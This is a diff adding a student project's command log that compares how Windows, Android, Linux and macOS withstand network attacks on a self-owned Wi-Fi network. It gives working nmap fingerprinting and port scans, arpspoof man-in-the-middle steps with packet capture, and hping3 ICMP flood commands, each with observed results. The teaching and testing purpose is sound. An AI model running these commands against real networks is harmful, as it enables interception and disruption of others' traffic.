@@ -1,0 +1,205 @@
+================================================================================
+ commands.txt
+ Comparative Analysis of Operating System Resilience to Network Attacks
+ on a Shared Wi-Fi Network  --  Operating Systems Project
+ Muhammad Saad  |  Krish Kumar  |  M. Abdullah Siddiqui
+================================================================================
+
+ ETHICS / SCOPE
+ --------------
+ Every command below was run ONLY against our own devices on a private network
+ we fully control (a personal Wi-Fi / phone hotspot). No third-party device or
+ traffic was ever scanned, intercepted, or disrupted. Do not run these against
+ any network or device you do not own and have permission to test.
+
+ Attacker machine : Kali Linux (running in a VM)
+ Target machines  : Windows laptop, Android phone, Ubuntu Linux, macOS laptop
+ Tools            : nmap, arpspoof (dsniff), Wireshark/tcpdump, hping3,
+                    our own C port scanner (portscan.c)
+
+ NOTE ON IP ADDRESSES
+ --------------------
+ IPs depend on the network you are on. On the phone hotspot our devices sat in
+ the 172.20.10.x range; on home Wi-Fi they were in 192.168.x.x. Replace the
+ example addresses below with the real ones from `ip addr` / `arp -a` on the day.
+
+
+================================================================================
+ 0.  FINDING DEVICES ON THE NETWORK  (recon)
+================================================================================
+
+# Show the attacker's own IP address and subnet
+ip addr
+ip a                              # short form
+
+# Show the default gateway (the router)
+ip route
+
+# List the devices currently in the ARP table (IP <-> MAC)
+arp -a
+ip neigh
+
+# Sweep the whole subnet to discover live hosts (ping scan, no port scan)
+nmap -sn 192.168.18.0/24
+nmap -sn 172.20.10.0/28
+
+# From the results, note the IP of each target (Windows / Android / Linux / macOS).
+
+
+================================================================================
+ 1.  ATTACK 1 - OS FINGERPRINTING   (nmap -A)
+================================================================================
+# -A  = aggressive: OS detection + service/version detection + scripts + traceroute
+# Run the same command against each target's IP and compare the output.
+
+nmap -A 192.168.18.103             # Windows target
+nmap -A 192.168.18.110             # Android target
+nmap -A 192.168.18.120             # Linux  target
+nmap -A 172.20.10.3                # macOS  target
+
+# Dedicated OS-detection only (faster, OS guess just from TCP/IP stack):
+nmap -O 192.168.18.103
+
+# Save a scan's full output to a file (for the report / repo):
+nmap -A 172.20.10.3 -oN results/nmap_macos.txt
+
+# What we observed:
+#   Android -> randomised MAC, no exact OS match (hardest to identify)
+#   Windows -> firewall drops probes, "too many matches", scan ~10x slower
+#   Linux   -> SSH banner reveals "Ubuntu" (identified instantly)
+#   macOS   -> AirPlay / screen-sharing services identify it as Apple
+
+
+================================================================================
+ 2.  ATTACK 2 - PORT / ATTACK-SURFACE SCAN
+================================================================================
+
+# --- 2a. with nmap ---
+# Scan the common/important ports and show their state (open/closed/filtered):
+nmap 192.168.18.103                               # default top-1000 ports
+nmap -p 22,80,135,139,443,445,3389,5900 172.20.10.3   # specific ports
+nmap -p- 172.20.10.3                              # ALL 65535 ports (slow)
+
+# --- 2b. with OUR OWN C scanner (code deliverable: portscan.c) ---
+# Compile:
+gcc -o portscan portscan.c
+
+# Run against a default list of common ports:
+./portscan 192.168.18.103
+
+# Run against a port range:
+./portscan 192.168.18.103 1 1024
+
+# The scanner classifies each port as open / closed / filtered using a
+# non-blocking connect() + select() timeout + getsockopt(SO_ERROR):
+#   connect() succeeds        -> open
+#   no reply before timeout   -> filtered  (firewall silently dropped it)
+#   ECONNREFUSED (RST back)   -> closed
+
+# What we observed:
+#   Windows -> all FILTERED (firewall silently drops probes)
+#   Android -> all CLOSED   (host refuses with RST, nothing listening)
+#   Linux   -> SSH + HTTP open
+#   macOS   -> 6 ports OPEN (AirPlay, Kerberos, screen-share VNC, Spotify)
+
+
+================================================================================
+ 3.  ATTACK 3 - MAN-IN-THE-MIDDLE   (ARP spoofing)
+================================================================================
+# Goal: poison the ARP caches so the victim's traffic routes through the attacker.
+# Replace <VICTIM_IP> and <GATEWAY_IP> with the real addresses.
+
+# Enable IP forwarding first, so traffic still flows through us (no full outage):
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+sudo sysctl -w net.ipv4.ip_forward=1
+
+# Stop the kernel from sending ICMP redirects (which would bypass us):
+sudo sysctl -w net.ipv4.conf.all.send_redirects=0
+
+# Run arpspoof in TWO terminals (one direction each):
+#  Terminal 1: tell the VICTIM that we are the gateway
+sudo arpspoof -i eth0 -t 192.168.18.110 192.168.18.1
+#  Terminal 2: tell the GATEWAY that we are the victim
+sudo arpspoof -i eth0 -t 192.168.18.1 192.168.18.110
+
+# Confirm the poisoning worked (on the victim, the gateway's MAC now = attacker's):
+arp -a
+
+# --- Capture the traffic while the spoof runs ---
+# Option A: Wireshark (GUI) - start a capture on eth0, filter: ip.addr == <VICTIM_IP>
+wireshark &
+
+# Option B: tcpdump (CLI) - write the capture to a .pcap file:
+sudo tcpdump -i eth0 host 192.168.18.110 -w captures/android.pcap
+
+# What we observed:
+#   We sat in the traffic path, BUT 100% of web traffic was TLS-encrypted
+#   (0 plaintext packets) -> we could not read any content.
+
+
+================================================================================
+ 4.  METADATA ANALYSIS   (what still leaks from the capture)
+================================================================================
+# Open the .pcap in Wireshark and apply display filters:
+
+dns                    # DNS lookups -> which websites were visited
+mdns                   # mDNS/Bonjour -> device names + advertised services
+tls.handshake.extensions_server_name   # SNI -> hostname inside TLS handshake
+http                   # any plaintext HTTP (we saw none)
+
+# Quick counts from the command line:
+tshark -r captures/android.pcap -Y "dns" -T fields -e dns.qry.name | sort -u
+tshark -r captures/android.pcap -Y "mdns" -T fields -e dns.qry.name | sort -u
+
+# What we observed:
+#   DNS  leaked sites: Google, YouTube, GitHub, Spotify, Teams, university LMS
+#   mDNS leaked "Abdullah's MacBook Air" + its sharing services
+#   Threat shifts from reading content -> traffic analysis (metadata)
+
+
+================================================================================
+ 5.  ATTACK 4 - DENIAL OF SERVICE   (hping3 flood)
+================================================================================
+# Same flood run identically against each OS. Replace <TARGET_IP> accordingly.
+# --icmp  = ICMP packets   --flood = send as fast as possible (no waiting)
+# -d 1400 = 1400-byte payload per packet (saturates bandwidth / fills buffers)
+
+sudo hping3 --icmp --flood -d 1400 172.20.10.3
+
+# Variations we used / can use:
+sudo hping3 --icmp --flood 172.20.10.3            # plain flood (little effect)
+sudo hping3 --icmp -i u100 -d 1400 172.20.10.3    # controlled rate (1 pkt / 100us)
+sudo hping3 --icmp -c 1000 -d 1400 172.20.10.3    # send exactly 1000 packets
+
+# Measure the impact FROM ANOTHER DEVICE while the flood runs:
+ping 172.20.10.3                                  # watch latency rise, loss climb
+
+# What we observed (latency / packet loss under the flood):
+#   Windows -> ~6 ms,   0% loss      (unaffected; firewall drops the flood)
+#   Android -> ~214 ms, brief loss   (degraded ~6x, still usable)
+#   macOS   -> RTT > 20 s, 66.2% loss (collapsed; bufferbloat)
+#   Resilience ranking: Windows > Android > macOS
+
+# Stop the flood with Ctrl+C in the hping3 terminal.
+
+
+================================================================================
+ 6.  GETTING FILES OFF THE KALI VM   (no internet needed, LAN transfer)
+================================================================================
+# Start a simple web server in the folder with the captures/results:
+python3 -m http.server 8000
+
+# Then on another device on the same network, open:
+#   http://<KALI_IP>:8000      and download the files.
+
+
+================================================================================
+ 7.  CLEANUP  (undo the MITM changes)
+================================================================================
+# Stop arpspoof (Ctrl+C) - it automatically re-sends correct ARP replies.
+# Turn IP forwarding back off:
+sudo sysctl -w net.ipv4.ip_forward=0
+
+================================================================================
+ END
+================================================================================
